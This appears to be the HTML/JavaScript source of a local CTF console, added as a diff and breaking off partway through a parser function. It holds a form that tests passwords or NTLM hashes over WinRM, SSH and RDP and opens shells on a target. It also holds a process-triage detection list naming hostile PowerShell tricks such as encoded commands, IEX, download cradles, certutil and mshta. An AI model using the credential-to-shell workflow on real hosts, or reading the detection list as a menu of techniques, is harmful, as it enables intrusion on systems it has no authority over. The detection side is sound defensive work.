@@ -1,0 +1,806 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Jeopardy</title>
+<style>
+  :root{
+    /* ventriloc-style palette: deep brown + orange + cream */
+    --bg:#3a120b; --bg-deep:#2a0c06; --panel:#481a10; --panel2:#571f13;
+    --line:rgba(236,106,45,.20); --line-soft:rgba(240,230,220,.08);
+    --txt:#f0e6dc; --dim:#c89b84; --accent:#ec6a2d; --accent-soft:#f3946b;
+    --ink:#2a0c06; --ok:#8ec08a; --bad:#ea6a4e; --warn:#e3a84f;
+    --mono:ui-monospace,"JetBrains Mono","Cascadia Code",Consolas,monospace;
+    --sans:system-ui,"Segoe UI","Helvetica Neue",Arial,sans-serif;
+    --serif:"Hoefler Text","Iowan Old Style","Palatino Linotype",Palatino,Georgia,"Times New Roman",serif;
+  }
+  *{box-sizing:border-box}
+  html{scroll-behavior:smooth}
+  body{margin:0;min-height:100vh;color:var(--txt);
+    font:15px/1.6 var(--sans);-webkit-font-smoothing:antialiased;
+    background:
+      radial-gradient(1200px 600px at 100% -200px,rgba(236,106,45,.16),transparent 55%),
+      radial-gradient(900px 600px at -10% 10%,rgba(236,106,45,.07),transparent 55%),
+      repeating-radial-gradient(circle at 50% 120%,transparent 0 78px,rgba(236,106,45,.035) 78px 79px),
+      var(--bg)}
+  header{padding:26px 34px 10px;display:flex;align-items:center;gap:16px}
+  .logo{font-weight:800;font-size:27px;letter-spacing:-.5px;color:var(--accent);display:flex;align-items:center;gap:6px}
+  .logo .mark{color:var(--accent);font-size:20px;transform:translateY(1px)}
+  .tagline{color:var(--dim);font-size:13px;letter-spacing:.3px;align-self:flex-end;padding-bottom:5px}
+  .hero{padding:4px 34px 22px;max-width:1080px}
+  .hero h1{font-family:var(--serif);font-weight:500;font-size:clamp(34px,5vw,56px);line-height:1.02;
+    margin:.1em 0 .18em;letter-spacing:-.5px;color:var(--txt)}
+  .hero h1 em{font-style:italic;color:var(--accent)}
+  .hero p{color:var(--dim);font-size:15px;margin:0;max-width:640px}
+  nav{display:flex;gap:4px;padding:0 28px;border-bottom:1px solid var(--line);position:sticky;top:0;z-index:10;
+    background:rgba(42,12,6,.82);backdrop-filter:blur(10px)}
+  nav button{background:none;border:0;color:var(--dim);padding:14px 18px;cursor:pointer;font-size:14px;
+    font-weight:600;border-bottom:2px solid transparent;transition:.15s}
+  nav button:hover{color:var(--txt)}
+  nav button.on{color:var(--accent);border-bottom-color:var(--accent)}
+  main{max-width:1240px;margin:0 auto;padding:28px 24px 90px}
+  .tab{display:none;animation:fade .25s ease} .tab.on{display:block}
+  @keyframes fade{from{opacity:0;transform:translateY(5px)}to{opacity:1;transform:none}}
+  h2{font-family:var(--serif);font-weight:500;margin:.1em 0 .5em;font-size:24px;letter-spacing:-.3px}
+  .card{background:linear-gradient(180deg,var(--panel),var(--bg-deep));border:1px solid var(--line);
+    border-radius:16px;padding:24px;margin-bottom:18px;box-shadow:0 12px 40px rgba(0,0,0,.3)}
+  label{display:block;color:var(--dim);font-size:12px;font-weight:600;margin:12px 0 5px;text-transform:uppercase;letter-spacing:.5px}
+  input,textarea{width:100%;background:var(--panel2);border:1px solid var(--line);border-radius:10px;
+    color:var(--txt);padding:11px 13px;font-size:14px;font-family:var(--mono);transition:.15s}
+  input:focus,textarea:focus{outline:none;border-color:var(--accent);box-shadow:0 0 0 3px rgba(236,106,45,.18)}
+  textarea{resize:vertical;min-height:140px;line-height:1.5}
+  .row{display:flex;gap:14px;flex-wrap:wrap} .row>div{flex:1;min-width:180px}
+  button.go{background:linear-gradient(95deg,var(--accent),var(--accent-soft));border:0;color:#fff;
+    padding:12px 26px;border-radius:30px;font-size:14px;font-weight:700;cursor:pointer;margin-top:18px;
+    transition:.15s;box-shadow:0 6px 18px rgba(236,106,45,.28)}
+  button.go:hover{filter:brightness(1.07);transform:translateY(-1px)} button.go:disabled{opacity:.5;cursor:default;transform:none}
+  .muted{color:var(--dim);font-size:13px}
+  table{width:100%;border-collapse:collapse;margin:10px 0;font-size:13.5px}
+  th,td{padding:9px 12px;border-bottom:1px solid var(--line-soft);text-align:left;vertical-align:top}
+  thead th{color:var(--dim);font-weight:600;font-size:11.5px;text-transform:uppercase;letter-spacing:.5px;
+    background:rgba(236,106,45,.05)}
+  tbody tr:hover{background:rgba(236,106,45,.05)}
+  .pill{display:inline-block;padding:2px 10px;border-radius:30px;font-size:12px;font-weight:600;white-space:nowrap}
+  .pill.ok{background:rgba(142,192,138,.16);color:var(--ok)} .pill.bad{background:rgba(234,106,78,.16);color:var(--bad)}
+  .pill.unk{background:rgba(227,168,79,.16);color:var(--warn)}
+  .verdict div{padding:8px 0;border-bottom:1px solid var(--line-soft);font-size:14px} .verdict div:last-child{border:0}
+  .cmd{background:var(--bg-deep);border:1px solid var(--line);border-radius:11px;padding:13px 15px;
+    font-family:var(--mono);font-size:13px;color:#f3e3d7;display:flex;justify-content:space-between;
+    align-items:center;gap:12px;margin-top:11px;word-break:break-all}
+  .cmd .btns{display:flex;gap:8px;flex-shrink:0}
+  .cmd button{background:var(--panel2);border:1px solid var(--line);color:var(--txt);
+    border-radius:8px;padding:7px 13px;font-size:12px;cursor:pointer;white-space:nowrap;transition:.15s}
+  .cmd button:hover{border-color:var(--accent)}
+  .cmd button.rec{border-color:var(--accent);color:#fff;background:rgba(236,106,45,.2)}
+  .drop{border:2px dashed var(--line);border-radius:16px;padding:46px;text-align:center;color:var(--dim);
+    cursor:pointer;transition:.15s;font-size:14px}
+  .drop:hover,.drop.over{border-color:var(--accent);color:var(--txt);background:rgba(236,106,45,.06)}
+  pre.out{background:var(--bg-deep);border:1px solid var(--line);border-radius:11px;padding:15px;overflow:auto;
+    font-family:var(--mono);font-size:12.5px;white-space:pre-wrap;word-break:break-word;max-height:560px;color:#f3e3d7}
+  .warn{color:var(--warn)} .spin{color:var(--accent)}
+  .cheatlinks{display:flex;flex-wrap:wrap;gap:8px;margin-bottom:6px}
+  .cheatlinks a{color:var(--dim);text-decoration:none;border:1px solid var(--line);padding:7px 13px;
+    border-radius:20px;font-size:13px;transition:.15s;cursor:pointer}
+  .cheatlinks a:hover{border-color:var(--accent);color:var(--txt)}
+  .cheatlinks a.on{background:rgba(236,106,45,.16);border-color:var(--accent);color:#fff}
+
+  /* --- process analyzer --- */
+  .proc-summary{font-size:13.5px;margin:4px 0 2px;line-height:1.7}
+  .proc-summary b{color:var(--txt)}
+  .lead{background:rgba(234,106,78,.08);border:1px solid rgba(234,106,78,.3);border-radius:11px;
+    padding:12px 15px;margin:12px 0;font-size:13.5px}
+  .lead b{color:var(--accent-soft)}
+  table.procs td{font-size:12.5px} table.procs code{font-family:var(--mono);font-size:12px;color:#f3d9c9;
+    background:rgba(236,106,45,.1);padding:1px 5px;border-radius:5px}
+  table.procs tr.clk{cursor:pointer}
+  .chips{display:flex;flex-wrap:wrap;gap:4px}
+  .chip{display:inline-block;padding:1.5px 8px;border-radius:20px;font-size:11px;font-weight:600;white-space:nowrap}
+  .chip.r{background:rgba(234,106,78,.18);color:var(--bad)} .chip.o{background:rgba(227,168,79,.18);color:var(--warn)}
+  .cmdcell{max-width:260px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;display:block}
+  tr.ln-self td{background:rgba(236,106,45,.14)!important;box-shadow:inset 3px 0 0 var(--accent)}
+  tr.ln-parent td{background:rgba(142,192,138,.12)!important;box-shadow:inset 3px 0 0 var(--ok)}
+  tr.ln-child td{background:rgba(227,168,79,.1)!important;box-shadow:inset 3px 0 0 var(--warn)}
+  .lnhint{font-size:12.5px;color:var(--dim);margin:8px 0}
+  .lnhint b.s{color:var(--accent)} .lnhint b.p{color:var(--ok)} .lnhint b.c{color:var(--warn)}
+
+  /* --- Start roadmap --- */
+  :root{--rm-rdp:#ec6a2d;--rm-files:#e3a84f;--rm-ssh:#8ec08a;--rm-ok:#5bc2d0;--rm-fail:#ea6a4e}
+  .rm-shell{display:grid;grid-template-columns:minmax(0,1fr);gap:18px}
+  @media(min-width:900px){.rm-shell{grid-template-columns:minmax(0,1fr) 360px;align-items:start}}
+  .rm-graph{position:relative;border:1px solid var(--line);border-radius:16px;padding:22px 18px 30px;overflow:hidden;
+    background:radial-gradient(circle at 1px 1px,var(--line) 1px,transparent 0) 0 0/22px 22px,
+      linear-gradient(180deg,var(--panel),var(--bg-deep))}
+  .rm-graph svg.rm-wires{position:absolute;inset:0;width:100%;height:100%;pointer-events:none;z-index:0}
+  .rm-tiers{position:relative;z-index:1;display:flex;flex-direction:column;gap:50px}
+  .rm-tier{display:flex;flex-wrap:wrap;gap:16px;justify-content:center;align-items:stretch}
+  .rm-tlabel{width:100%;text-align:center;font-family:var(--mono);font-size:11px;letter-spacing:1.5px;
+    text-transform:uppercase;color:var(--dim);margin-bottom:-2px;opacity:.85}
+  .rm-node{position:relative;text-align:left;cursor:pointer;background:var(--panel2);border:1px solid var(--line);
+    border-left:4px solid var(--nc,var(--line));border-radius:11px;padding:12px 14px;display:flex;flex-direction:column;
+    gap:3px;flex:1 1 200px;min-width:190px;max-width:280px;transition:transform .12s,box-shadow .12s;color:var(--txt);font-family:inherit}
+  .rm-node:hover{transform:translateY(-2px);box-shadow:0 8px 22px -10px rgba(0,0,0,.6)}
+  .rm-node.active{background:var(--panel2);background:color-mix(in srgb,var(--nc) 16%,var(--panel2));box-shadow:0 0 0 2px var(--nc) inset}
+  .rm-node .rm-nt{font-weight:700;font-size:15px;line-height:1.15}
+  .rm-node .rm-ns{font-size:12px;color:var(--dim);font-family:var(--mono)}
+  .rm-node .rm-tag{position:absolute;top:8px;right:10px;font-family:var(--mono);font-size:10px;color:var(--dim)}
+  .rm-c-rdp{--nc:var(--rm-rdp)} .rm-c-files{--nc:var(--rm-files)} .rm-c-ssh{--nc:var(--rm-ssh)}
+  .rm-c-ok{--nc:var(--rm-ok)} .rm-c-fail{--nc:var(--rm-fail)}
+  .rm-panel{background:linear-gradient(180deg,var(--panel),var(--bg-deep));border:1px solid var(--line);border-radius:16px;overflow:hidden}
+  @media(min-width:900px){.rm-panel{position:sticky;top:64px}}
+  .rm-phead{padding:16px 17px 14px;border-top:4px solid var(--nc,var(--accent));border-bottom:1px solid var(--line);
+    background:var(--panel);background:color-mix(in srgb,var(--nc,var(--accent)) 12%,var(--panel))}
+  .rm-phead .rm-kick{font-family:var(--mono);font-size:11px;letter-spacing:1.5px;text-transform:uppercase;color:var(--nc,var(--accent));font-weight:700}
+  .rm-phead h3{font-family:var(--serif);font-weight:500;margin:3px 0 5px;font-size:21px;line-height:1.12;color:var(--txt)}
+  .rm-phead p{margin:0;color:var(--dim);font-size:13px;line-height:1.55}
+  .rm-pbody{padding:14px 17px 18px}
+  .rm-actions{display:flex;flex-wrap:wrap;gap:8px;margin-bottom:4px}
+  .rm-act{font-size:13px;font-weight:700;border:0;border-radius:30px;padding:9px 16px;cursor:pointer;
+    background:var(--nc,var(--accent));color:#2a0c06}
+  .rm-act:hover{filter:brightness(1.08)}
+  .rm-grp{margin-top:15px} .rm-grp:first-child{margin-top:10px}
+  .rm-grp h4{font-weight:700;font-size:13.5px;margin:0 0 8px;display:flex;align-items:center;gap:7px;color:var(--txt)}
+  .rm-grp h4 .rm-dot{width:7px;height:7px;border-radius:50%;background:var(--nc,var(--accent));flex:none}
+  .rm-cmd{position:relative;background:var(--bg-deep);border:1px solid var(--line);border-radius:9px;margin-bottom:7px}
+  .rm-cmd pre{margin:0;padding:9px 38px 9px 11px;overflow-x:auto;font-family:var(--mono);font-size:12px;
+    line-height:1.5;color:#f3e3d7;white-space:pre-wrap;word-break:break-word}
+  .rm-cmd .rm-note{display:block;padding:0 11px 8px;font-family:var(--mono);font-size:11px;color:var(--dim)}
+  .rm-cmd .rm-cp{position:absolute;top:6px;right:6px;width:26px;height:26px;border-radius:6px;border:1px solid var(--line);
+    background:var(--panel2);color:var(--dim);cursor:pointer;font-size:11px}
+  .rm-cmd .rm-cp:hover{color:var(--txt);border-color:var(--accent)}
+  .rm-nexts{margin-top:16px;border-top:1px dashed var(--line);padding-top:12px}
+  .rm-nexts .rm-lbl{font-family:var(--mono);font-size:11px;letter-spacing:1px;text-transform:uppercase;color:var(--dim);margin-bottom:8px}
+  .rm-goto{font-family:var(--mono);font-size:12.5px;padding:6px 12px;border-radius:30px;cursor:pointer;
+    background:var(--panel2);border:1px solid var(--line);color:var(--txt);margin:0 6px 6px 0}
+  .rm-goto:hover{border-color:var(--accent);color:var(--accent)}
+  .rm-goto::before{content:"→ ";color:var(--dim)}
+
+  /* --- rendered markdown --- */
+  .md{font-size:14.5px}
+  .md h1{font-family:var(--serif);font-weight:500;font-size:30px;margin:.2em 0 .5em;padding-bottom:.3em;border-bottom:1px solid var(--line)}
+  .md h2{font-family:var(--serif);font-weight:500;font-size:23px;margin:1.3em 0 .5em;color:var(--txt)}
+  .md h2::before{content:"";display:inline-block;width:3px;height:18px;background:var(--accent);
+    border-radius:3px;margin-right:10px;vertical-align:-3px}
+  .md h3{font-size:16px;font-weight:700;margin:1.1em 0 .4em;color:var(--accent-soft)}
+  .md p{margin:.6em 0} .md ul{margin:.5em 0;padding-left:22px} .md li{margin:.25em 0}
+  .md a{color:var(--accent-soft);text-decoration:none;border-bottom:1px solid rgba(243,148,107,.35)}
+  .md a:hover{border-bottom-color:var(--accent-soft)}
+  .md code{background:rgba(236,106,45,.14);color:#f3d9c9;padding:1.5px 6px;border-radius:5px;
+    font-family:var(--mono);font-size:.9em}
+  .md pre{background:var(--bg-deep);border:1px solid var(--line);border-radius:11px;padding:14px;overflow:auto;margin:.7em 0}
+  .md pre code{background:none;color:#f3e3d7;padding:0;font-size:12.5px;line-height:1.55}
+  .md blockquote{margin:.7em 0;padding:4px 16px;border-left:3px solid var(--accent);
+    background:rgba(236,106,45,.07);border-radius:0 8px 8px 0;color:#e7d6c9}
+  .md table{margin:.8em 0} .md hr{border:0;border-top:1px solid var(--line);margin:1.2em 0}
+  .md strong{color:#fff}
+</style>
+</head>
+<body>
+<header>
+  <span class="logo">jeopardy<span class="mark">&#9656;</span></span>
+  <span class="tagline">CTF console &middot; local, offline</span>
+</header>
+<div class="hero">
+  <h1>Together, we turn <em>data</em> into <em>flags</em>.</h1>
+  <p>Reference, auto-solvers, target connection and Windows process triage — all offline, on this machine.</p>
+</div>
+<nav>
+  <button class="on" data-tab="start">&#128506; Start</button>
+  <button data-tab="connect">&#127919; Connect</button>
+  <button data-tab="solvers">&#129513; Solvers</button>
+  <button data-tab="procs">&#128269; Processes</button>
+  <button data-tab="cheats">&#128209; Cheatsheets</button>
+</nav>
+<main>
+
+  <section class="tab on" id="start">
+    <div class="rm-shell">
+      <section class="rm-graph" aria-label="Start roadmap">
+        <svg class="rm-wires" id="rmWires" preserveAspectRatio="none" aria-hidden="true"></svg>
+        <div class="rm-tiers" id="rmTiers"></div>
+      </section>
+      <aside class="rm-panel" id="rmPanel">
+        <div class="rm-phead" id="rmHead">
+          <div class="rm-kick" id="rmKick"></div>
+          <h3 id="rmTitle"></h3>
+          <p id="rmDesc"></p>
+        </div>
+        <div class="rm-pbody" id="rmBody"></div>
+      </aside>
+    </div>
+  </section>
+
+  <section class="tab" id="connect">
+    <div class="card">
+      <h2>Connect to target</h2>
+      <p class="muted">Enter the details — I'll check which ports are open, whether the creds work for WinRM/SSH/RDP,
+        and give you a ready command. Nothing leaves this machine.</p>
+      <div class="row">
+        <div><label>IP / host</label><input id="ip" placeholder="10.0.0.10" autocomplete="off"></div>
+        <div><label>User</label><input id="user" placeholder="Administrator" autocomplete="off"></div>
+      </div>
+      <div class="row">
+        <div><label>Password</label><input id="password" type="password" autocomplete="off"></div>
+        <div><label>or NTLM hash (opt.)</label><input id="nthash" placeholder="aad3b...:ff..." autocomplete="off"></div>
+      </div>
+      <button class="go" id="checkBtn">Check</button>
+      <span id="checkMsg" class="muted" style="margin-left:12px"></span>
+    </div>
+    <div class="card" id="result" style="display:none">
+      <h2>Ports</h2>
+      <table id="ports"></table>
+      <h2 style="margin-top:22px">Verdict</h2>
+      <div class="verdict" id="verdict"></div>
+      <h2 style="margin-top:22px">Shell commands</h2>
+      <div id="cmds"></div>
+      <p class="muted" id="missing"></p>
+    </div>
+  </section>
+
+  <section class="tab" id="solvers">
+    <div class="card">
+      <h2>Auto-solver</h2>
+      <p class="muted">Drop a file (image, pcap, binary, log, archive…). It goes through
+        <code>scripts/ctf</code> — which picks the right solver itself.</p>
+      <div class="drop" id="drop">&#11014; Drag a file here or click</div>
+      <input type="file" id="file" style="display:none">
+    </div>
+    <div class="card" id="solveOut" style="display:none">
+      <h2>Result</h2>
+      <pre class="out" id="solveText"></pre>
+    </div>
+  </section>
+
+  <section class="tab" id="procs">
+    <div class="card">
+      <h2>Windows process analysis</h2>
+      <p class="muted">Paste the host's process output — I'll flag the suspicious ones by deterministic rules
+        (the same red flags as in the handbook) and show <b>who launched what</b>. This is
+        <b>suspicion ranking, not an oracle</b>: the decision is yours. No AI, all local.</p>
+      <div class="cmd"><span id="csvCmd">Get-CimInstance Win32_Process | Select-Object ProcessId,ParentProcessId,Name,ExecutablePath,CommandLine | ConvertTo-Csv -NoTypeInformation</span>
+        <span class="btns"><button onclick="copyCmd(this)" data-c="Get-CimInstance Win32_Process | Select-Object ProcessId,ParentProcessId,Name,ExecutablePath,CommandLine | ConvertTo-Csv -NoTypeInformation">copy</button></span></div>
+      <label style="margin-top:16px">Output (CSV from ConvertTo-Csv, or Format-List)</label>
+      <textarea id="procIn" placeholder='"ProcessId","ParentProcessId","Name","ExecutablePath","CommandLine"&#10;"1234","567","svchost.exe","C:\Windows\System32\svchost.exe","..."'></textarea>
+      <button class="go" id="procBtn">Analyze</button>
+      <span id="procMsg" class="muted" style="margin-left:12px"></span>
+    </div>
+    <div class="card" id="procOut" style="display:none">
+      <div class="proc-summary" id="procSummary"></div>
+      <div id="procLead"></div>
+      <div class="lnhint" id="procLnHint" style="display:none"></div>
+      <div id="procTable"></div>
+      <blockquote class="md" style="margin-top:14px"><b>Signature isn't visible in this output.</b> Check it separately on the host:
+        <code>Get-AuthenticodeSignature &lt;path.exe&gt; | Select Status,SignerCertificate</code> — a valid Microsoft signature clears most suspicion.</blockquote>
+    </div>
+  </section>
+
+  <section class="tab" id="cheats">
+    <div class="card">
+      <div class="cheatlinks" id="cheatLinks"></div>
+    </div>
+    <div class="card"><div class="md" id="cheatBody">Pick a cheatsheet &#8593;</div></div>
+  </section>
+
+</main>
+<script>
+const TOKEN="__TOKEN__";
+const q=s=>document.querySelector(s);
+const api=(p,o={})=>fetch(p+(p.includes("?")?"&":"?")+"token="+TOKEN,Object.assign({headers:{"X-Token":TOKEN}},o));
+
+// ---- markdown renderer (compact, offline, no deps) ----
+function esc(s){return(s+"").replace(/[&<>"]/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;"}[c]));}
+function inlineMd(s){
+  const codes=[];
+  s=s.replace(/`([^`]+)`/g,(m,c)=>{codes.push(c);return "\u0001"+(codes.length-1)+"\u0001";});
+  s=esc(s);
+  s=s.replace(/\[([^\]]+)\]\(([^)\s]+)\)/g,(m,t,u)=>'<a href="'+u+'" target="_blank" rel="noopener">'+t+'</a>');
+  s=s.replace(/\*\*([^*]+)\*\*/g,"<strong>$1</strong>");
+  s=s.replace(/\u0001(\d+)\u0001/g,(m,i)=>"<code>"+esc(codes[i])+"</code>");
+  return s;
+}
+function mdToHtml(md){
+  const L=md.replace(/\r/g,"").split("\n"); const out=[]; let i=0, inList=false;
+  const closeList=()=>{if(inList){out.push("</ul>");inList=false;}};
+  while(i<L.length){
+    let line=L[i];
+    if(/^```/.test(line)){                                   // code fence
+      const buf=[]; i++;
+      while(i<L.length && !/^```/.test(L[i])){buf.push(L[i]);i++;}
+      i++; closeList(); out.push("<pre><code>"+esc(buf.join("\n"))+"</code></pre>"); continue;
+    }
+    // table: header row + separator
+    if(/^\s*\|.*\|\s*$/.test(line) && i+1<L.length && /^\s*\|?[\s:|-]+\|?\s*$/.test(L[i+1]) && L[i+1].includes("-")){
+      const cells=r=>r.trim().replace(/^\||\|$/g,"").split("|").map(c=>c.trim());
+      const head=cells(line); i+=2; const rows=[];
+      while(i<L.length && /^\s*\|.*\|\s*$/.test(L[i])){rows.push(cells(L[i]));i++;}
+      closeList();
+      out.push("<table><thead><tr>"+head.map(h=>"<th>"+inlineMd(h)+"</th>").join("")+"</tr></thead><tbody>"
+        +rows.map(r=>"<tr>"+r.map(c=>"<td>"+inlineMd(c)+"</td>").join("")+"</tr>").join("")+"</tbody></table>");
+      continue;
+    }
+    let m;
+    if(m=line.match(/^(#{1,6})\s+(.*)$/)){closeList();const n=m[1].length;out.push("<h"+n+">"+inlineMd(m[2])+"</h"+n+">");i++;continue;}
+    if(/^\s*(---+|___+|\*\*\*+)\s*$/.test(line)){closeList();out.push("<hr>");i++;continue;}
+    if(m=line.match(/^>\s?(.*)$/)){                           // blockquote (merge consecutive)
+      const buf=[]; while(i<L.length && (m=L[i].match(/^>\s?(.*)$/))){buf.push(m[1]);i++;}
+      closeList(); out.push("<blockquote>"+inlineMd(buf.join(" "))+"</blockquote>"); continue;
+    }
+    if(m=line.match(/^\s*[-*]\s+(.*)$/)){if(!inList){out.push("<ul>");inList=true;}out.push("<li>"+inlineMd(m[1])+"</li>");i++;continue;}
+    if(/^\s*$/.test(line)){closeList();i++;continue;}
+    closeList(); out.push("<p>"+inlineMd(line)+"</p>"); i++;
+  }
+  closeList(); return out.join("\n");
+}
+
+// ---- tabs ----
+document.querySelectorAll("nav button").forEach(b=>b.onclick=()=>{
+  document.querySelectorAll("nav button").forEach(x=>x.classList.remove("on"));
+  document.querySelectorAll(".tab").forEach(x=>x.classList.remove("on"));
+  b.classList.add("on"); q("#"+b.dataset.tab).classList.add("on");
+  if(b.dataset.tab==="cheats" && !window._cheatLoaded){window._cheatLoaded=1;loadCheat("INDEX.md");}
+  if(b.dataset.tab==="start" && window.rmDraw){window.rmDraw();}
+});
+
+// ---- Connect ----
+q("#checkBtn").onclick=async()=>{
+  const body={ip:q("#ip").value,user:q("#user").value,password:q("#password").value,nthash:q("#nthash").value};
+  if(!body.ip){q("#checkMsg").textContent="enter an IP";return;}
+  q("#checkBtn").disabled=true; q("#checkMsg").innerHTML='<span class="spin">scanning…</span>';
+  try{
+    const r=await(await api("/api/check",{method:"POST",body:JSON.stringify(body)})).json();
+    if(r.error){q("#checkMsg").innerHTML='<span class="warn">'+r.error+'</span>';return;}
+    renderResult(r,body); q("#checkMsg").textContent="";
+  }catch(e){q("#checkMsg").innerHTML='<span class="warn">error: '+e+'</span>';}
+  finally{q("#checkBtn").disabled=false;}
+};
+function pill(st){const m={ok:["ok","✓ valid"],bad:["bad","✗ no"],unknown:["unk","? not checked"]};const[c,t]=m[st]||m.unknown;return'<span class="pill '+c+'">'+t+'</span>';}
+function renderResult(r,body){
+  q("#result").style.display="block";
+  let pt="<thead><tr><th>Port</th><th>State</th><th>Creds</th></tr></thead><tbody>";
+  const am={"5985 (winrm)":"winrm","5986 (winrm-tls)":"winrm","22 (ssh)":"ssh","3389 (rdp)":"rdp"};
+  for(const[k,open] of Object.entries(r.ports)){const a=r.auth[am[k]];
+    pt+="<tr><td>"+k+"</td><td><span class='pill "+(open?"ok":"bad")+"'>"+(open?"open":"closed")+"</span></td><td>"
+      +(open&&a?pill(a.state)+" <span class='muted'>"+(a.why||"")+"</span>":"—")+"</td></tr>";}
+  q("#ports").innerHTML=pt+"</tbody>";
+  q("#verdict").innerHTML=r.verdict.map(v=>"<div>"+esc(v)+"</div>").join("")||"<div class='muted'>—</div>";
+  const order=["winrm","ssh","rdp"];
+  q("#cmds").innerHTML=order.filter(m=>r.commands[m]).map(m=>{const rec=(m===r.recommended);
+    return '<div class="cmd"><span>'+esc(r.commands[m])+'</span><span class="btns">'
+      +'<button onclick="copyCmd(this)" data-c="'+esc(r.commands[m])+'">copy</button>'
+      +'<button class="'+(rec?"rec":"")+'" onclick=\'openShell("'+m+'")\'>'+(rec?"★ ":"")+'open shell</button></span></div>';}).join("");
+  window._shellBody=body;
+  q("#missing").textContent=r.missing_tools.length?"Not installed: "+r.missing_tools.join(", ")+" — the related checks/shells are unavailable until you install it (bash scripts/install-arch.sh).":"";
+}
+function copyCmd(b){navigator.clipboard.writeText(b.dataset.c);const t=b.textContent;b.textContent="✓";setTimeout(()=>b.textContent=t,900);}
+async function openShell(method){
+  const body=Object.assign({method},window._shellBody);
+  const r=await(await api("/api/shell",{method:"POST",body:JSON.stringify(body)})).json();
+  alert(r.ok?("Launched "+r.launched+" in "+r.terminal):("Failed: "+r.error));
+}
+
+// ---- Solvers ----
+const drop=q("#drop"),file=q("#file");
+drop.onclick=()=>file.click();
+drop.ondragover=e=>{e.preventDefault();drop.classList.add("over");};
+drop.ondragleave=()=>drop.classList.remove("over");
+drop.ondrop=e=>{e.preventDefault();drop.classList.remove("over");if(e.dataTransfer.files[0])send(e.dataTransfer.files[0]);};
+file.onchange=()=>{if(file.files[0])send(file.files[0]);};
+async function send(f){
+  q("#solveOut").style.display="block"; q("#solveText").textContent="working on "+f.name+"…";
+  const r=await(await api("/api/solve",{method:"POST",headers:{"X-Token":TOKEN,"X-Filename":f.name},body:f})).json();
+  q("#solveText").textContent=r.error?("error: "+r.error):r.output;
+}
+
+// ======================================================================
+// Process analyzer — DETERMINISTIC rules (no AI).
+// Rule source = the "red flags" table in jeopardy/07-windows-rdp.md.
+// ======================================================================
+const SYS=["system","smss","csrss","wininit","services","lsass","svchost","winlogon",
+  "explorer","taskhostw","taskhost","dwm","spoolsv","runtimebroker","fontdrvhost",
+  "searchindexer","conhost","sihost","ctfmon","dllhost","lsaiso","searchapp","registry"];
+// reliable expected parents (for the parent-anomaly rule)
+const EXP_PARENT={svchost:"services",lsass:"wininit",services:"wininit",
+  csrss:"smss",wininit:"smss",winlogon:"smss"};
+const SCRIPT_HOSTS=["powershell","pwsh","wscript","cscript","mshta","rundll32","regsvr32",
+  "cmd","certutil","bitsadmin","msbuild","installutil","regasm"];
+const CMD_BAD=[
+  [/-enc(odedcommand)?\b/i,"-enc (encoded command)"],
+  [/\b-nop(rofile)?\b/i,"-nop"],
+  [/-w(indowstyle)?\s+hidden/i,"-w hidden"],
+  [/(executionpolicy|-ep?)\s+bypass/i,"bypass execpolicy"],
+  [/\bIEX\b|Invoke-Expression/i,"IEX"],
+  [/Download(String|File|Data)/i,"Download*"],
+  [/FromBase64String/i,"base64"],
+  [/Net\.WebClient|WebRequest|Start-BitsTransfer/i,"WebClient"],
+  [/\bcertutil\b/i,"certutil"],
+  [/\bbitsadmin\b/i,"bitsadmin"],
+  [/\bmshta\b/i,"mshta"],
+  [/https?:\/\//i,"URL in cmdline"],
+];
+const SUSP_PATH=/\\Temp\\|\\AppData\\|\\Users\\|\\ProgramData\\|\\Downloads\\|\\Public\\|%temp%/i;
+const base=n=>(n||"").toLowerCase().replace(/\.exe$/,"").trim();
+
+function lev(a,b){ // Damerau/OSA: adjacent transposition (scvhost<->svchost) = 1
+  const m=a.length,n=b.length; if(Math.abs(m-n)>2) return 9;
+  const d=[]; for(let i=0;i<=m;i++) d[i]=[i];
+  for(let j=0;j<=n;j++) d[0][j]=j;
+  for(let i=1;i<=m;i++)for(let j=1;j<=n;j++){
+    const cost=a[i-1]===b[j-1]?0:1;
+    d[i][j]=Math.min(d[i-1][j]+1,d[i][j-1]+1,d[i-1][j-1]+cost);
+    if(i>1&&j>1&&a[i-1]===b[j-2]&&a[i-2]===b[j-1])
+      d[i][j]=Math.min(d[i][j],d[i-2][j-2]+1);
+  }
+  return d[m][n];
+}
+function pathOk(nm,p){ // is the system path correct
+  const lp=p.toLowerCase();
+  if(nm==="explorer") return /\\windows\\explorer\.exe$/.test(lp)||/\\windows\\[^\\]+$/.test(lp.replace(/\\explorer\.exe$/,"\\x"));
+  return /\\windows\\(system32|syswow64)\\/.test(lp);
+}
+
+// --- parsers (CSV / Format-List) ---
+function parseCsv(text){
+  const rows=[];let row=[],f="",i=0,qd=false;
+  while(i<text.length){const c=text[i];
+    if(qd){ if(c==='"'){ if(text[i+1]==='"'){f+='"';i+=2;continue;} qd=false;i++;continue;} f+=c;i++;continue;}
+    if(c==='"'){qd=true;i++;continue;}
+    if(c===","){row.push(f);f="";i++;continue;}
+    if(c==="\r"){i++;continue;}
+    if(c==="\n"){row.push(f);rows.push(row);row=[];f="";i++;continue;}
+    f+=c;i++;}
+  if(f!==""||row.length){row.push(f);rows.push(row);}
+  return rows.filter(r=>!(r.length===1&&r[0].trim()===""));
+}
+const FIELDS={processid:"pid",parentprocessid:"ppid",name:"name",executablepath:"path",commandline:"cmd"};
+function fromCsv(text){
+  const rows=parseCsv(text); if(!rows.length) return null;
+  const head=rows[0].map(h=>h.toLowerCase().replace(/[^a-z]/g,""));
+  const idx={}; head.forEach((h,i)=>{if(FIELDS[h])idx[FIELDS[h]]=i;});
+  if(idx.name===undefined && idx.pid===undefined) return null;
+  const cols=new Set(Object.keys(idx));
+  const recs=rows.slice(1).map(r=>{const o={};for(const k in idx)o[k]=(r[idx[k]]||"").trim();return o;})
+    .filter(o=>(o.name&&o.name!=="")||o.pid);
+  return {recs,cols};
+}
+function fromFl(text){
+  const lines=text.replace(/\r/g,"").split("\n");
+  if(!/^\s*(ProcessId|Name|ParentProcessId|ExecutablePath|CommandLine)\s*:/mi.test(text)) return null;
+  const recs=[];let cur={},last=null,has=false;const cols=new Set();
+  const push=()=>{if(has){recs.push(cur);}cur={};has=false;last=null;};
+  for(const raw of lines){
+    if(/^\s*$/.test(raw)){push();continue;}
